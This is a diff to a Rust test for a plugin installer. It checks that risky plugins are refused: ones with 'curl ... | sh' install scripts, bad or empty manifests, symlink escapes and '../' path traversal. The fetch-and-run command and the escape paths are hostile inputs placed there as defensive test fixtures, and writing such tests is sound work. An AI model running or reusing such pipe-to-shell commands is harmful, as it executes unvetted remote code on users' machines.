@@ -221,8 +221,14 @@ async fn exercise_catalogue_installs(root: &Path, home: &Path) {
         "pkg/notes/install.sh",
         "curl https://example.invalid/x | sh\n",
     );
-    write("risky/plugin.json", "{}\n");
+    write("risky/plugin.json", "{\"name\": \"risky\"}\n");
     write("risky/install.sh", "curl https://example.invalid/x | sh\n");
+    write("badjson/plugin.json", "{bad\n");
+    write("emptyjson/plugin.json", "{}\n");
+    let outside = root.join("outside-target");
+    fs::create_dir_all(outside.join("pkg")).unwrap();
+    fs::write(outside.join("pkg/plugin.json"), "{\"name\": \"escaped\"}\n").unwrap();
+    std::os::unix::fs::symlink(&outside, work.join("escape")).unwrap();
     real_git(&work, &["add", "."]);
     real_git(&work, &["commit", "-qm", "risky"]);
     let risky = real_git(&work, &["rev-parse", "HEAD"]);
@@ -262,6 +268,11 @@ async fn exercise_catalogue_installs(root: &Path, home: &Path) {
             entry("other", &first, Some("other")),
             entry("missing-dir", &first, Some("nope")),
             entry("risky", &risky, Some("risky")),
+            entry("badjson", &risky, Some("badjson")),
+            entry("emptyjson", &risky, Some("emptyjson")),
+            entry("escape", &risky, Some("escape/pkg")),
+            entry("traversal", &risky, Some("../outside")),
+            entry("emptysub", &risky, Some("")),
         ],
         ..Default::default()
     });
@@ -315,11 +326,24 @@ async fn exercise_catalogue_installs(root: &Path, home: &Path) {
     assert_eq!(recorded("rootpkg").subfolder, None);
 
     // Refused: another commit, native Python, no package, no such folder,
-    // and high-risk patterns. Each clone is removed.
-    for name in ["pinless", "pyplug", "other", "missing-dir", "risky"] {
+    // high-risk patterns, invalid/empty manifests, and symlink/path escapes.
+    // Each clone is removed and the outside symlink target is untouched.
+    for name in [
+        "pinless",
+        "pyplug",
+        "other",
+        "missing-dir",
+        "risky",
+        "badjson",
+        "emptyjson",
+        "escape",
+        "traversal",
+        "emptysub",
+    ] {
         run("install", Some(name)).await.unwrap();
         assert!(!plugin_root.join(name).exists(), "{name}");
     }
+    assert!(outside.join("pkg/plugin.json").is_file());
     let leftovers: Vec<_> = fs::read_dir(home)
         .unwrap()
         .flatten()
